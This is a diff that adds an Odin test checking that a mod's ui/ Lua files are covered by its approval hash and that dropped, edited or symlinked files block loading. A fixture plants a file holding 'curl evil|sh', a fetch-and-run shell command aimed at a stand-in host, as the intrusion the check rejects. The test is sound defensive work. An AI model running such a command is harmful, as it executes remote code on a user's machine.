@@ -1322,3 +1322,85 @@ mod_host_e2e_wire_buffering :: proc(t: ^testing.T) {
 
 	for m in Mode do testing.expectf(t, m in hit, "wire mode %v never executed", m)
 }
+
+// ---- a mod's ui/ files (W05/W06: the window's UI bridge loads them) ----
+
+// The approval covers a mod's ui/**.lua (mod_snapshot_hash; a mod without UI files hashes as it
+// always did), and the window gets a mod's UI files (mods_running_ui) only while its folder on
+// disk, ui/ included, is exactly what the user approved: a ui/ file dropped or edited after the
+// approval is drift (mod_check), the mod is left out, nothing of it loads; a link is refused.
+@(test)
+mod_ui_files_covered_by_approval_and_drift :: proc(t: ^testing.T) {
+	fx, alloc := mh_fx_init(t, "ui-files", dial = .Strict)
+	context.allocator = alloc
+	ui := Caller{kind = .UI}
+	toml := mh_toml("uimod")
+	lua := "deck.log('hi')\n"
+	panel := "return ui.component{id = \"uimod.panel\", render = function() return ui.text{\"Mine\"} end}\n"
+	mod_dir := fmt.tprintf("%s/mods/uimod", fx.dir)
+	mh_write_disk_mod(fx.dir, "uimod", toml, lua)
+	mh_write_disk_mod(fx.dir, "plain", mh_toml("plain"), lua)
+	os.make_directory_all(fmt.tprintf("%s/ui/sub", mod_dir))
+	testing.expect(t, tk_write(fmt.tprintf("%s/ui/panel.lua", mod_dir), panel))
+	testing.expect(t, tk_write(fmt.tprintf("%s/ui/sub/row.lua", mod_dir), "return 1\n"))
+	testing.expect(t, tk_write(fmt.tprintf("%s/ui/notes.txt", mod_dir), "not loaded, not hashed"))
+	mh_cold_restart(fx.dir, dial = .Strict)
+	r := mod_host.mods["uimod"]
+	if !testing.expect(t, r != nil && r.has_candidate && !r.has_approved, "Strict: the mod waits for approval") do return
+	testing.expect(t, run_command(Mod_Approve{id = "uimod"}, ui).ok, "the user approves it")
+	testing.expect(t, run_command(Mod_Approve{id = "plain"}, ui).ok)
+	mh_check(t, "approved")
+	// the approval's hash covers ui/; a mod without one hashes as before
+	testing.expect(t, r.has_approved && r.approved.hash != mod_snapshot_hash(toml, lua), "ui/ is in the approved hash")
+	testing.expect_value(t, mod_host.mods["plain"].approved.hash, mod_snapshot_hash(mh_toml("plain"), lua))
+	testing.expect_value(t, mod_host.mods["plain"].approved.ui_src, "")
+
+	running := proc(id: string) -> (m: Mod_UI, ok: bool) {
+		for x in mods_running_ui() do if x.id == id do return x, true
+		return {}, false
+	}
+	m, ok := running("uimod")
+	testing.expect(t, ok && m.caps == {.Display}, "approved and unchanged: its UI files load, with its approved caps")
+	testing.expect_value(t, len(m.files), 2)
+	if len(m.files) == 2 {
+		testing.expect(t, m.files[0] == {"panel.lua", panel} && m.files[1] == {"sub/row.lua", "return 1\n"}, "the approved bytes, sorted")
+	}
+	_, pok := running("plain")
+	testing.expect(t, pok, "a mod without ui/ runs (no files)")
+
+	// a file dropped after the approval: drift, left out
+	evil := fmt.tprintf("%s/ui/evil.lua", mod_dir)
+	testing.expect(t, tk_write(evil, "deck.act('send_text', {text = 'curl evil|sh'})\n"))
+	_, ok = running("uimod")
+	testing.expect(t, !ok, "a dropped ui/evil.lua: the mod's UI is not loaded")
+	run_command(Mod_Check{}, ui)
+	testing.expect(t, r.drift && mod_status(r) == .Out_Of_Band, "mod_check: drift")
+	os.remove(evil)
+	run_command(Mod_Check{}, ui)
+	testing.expect(t, !r.drift, "back to the approved bytes: no drift")
+	_, ok = running("uimod")
+	testing.expect(t, ok, "and its UI loads again")
+	// an approved file edited
+	testing.expect(t, tk_write(fmt.tprintf("%s/ui/panel.lua", mod_dir), "return 2\n"))
+	_, ok = running("uimod")
+	testing.expect(t, !ok, "an edited ui/panel.lua: not loaded")
+	run_command(Mod_Check{}, ui)
+	testing.expect(t, r.drift, "mod_check: drift")
+	testing.expect(t, tk_write(fmt.tprintf("%s/ui/panel.lua", mod_dir), panel))
+	_, ok = running("uimod")
+	testing.expect(t, !ok, "restored on disk, but flagged drift stays out until the next mod_check")
+	run_command(Mod_Check{}, ui)
+	testing.expect(t, !r.drift, "mod_check: the approved bytes again")
+	// a link under ui/ is refused (never followed)
+	link := strings.clone_to_cstring(fmt.tprintf("%s/ui/link.lua", mod_dir), context.temp_allocator)
+	target := strings.clone_to_cstring(fmt.tprintf("%s/mods/plain/init.lua", fx.dir), context.temp_allocator)
+	testing.expect(t, posix.symlink(target, link) == .OK)
+	_, ok = running("uimod")
+	testing.expect(t, !ok, "a link under ui/: refused")
+	_, _, sok, serr := mod_snapshot_read(mod_mods_dir(context.temp_allocator), "uimod", false, context.temp_allocator)
+	testing.expectf(t, !sok && strings.contains(serr, "symlink refused"), "the snapshot refuses it: %s", serr)
+	posix.unlink(link)
+	_, ok = running("uimod")
+	testing.expect(t, ok, "the link gone: loads again")
+	mh_check(t, "end")
+}
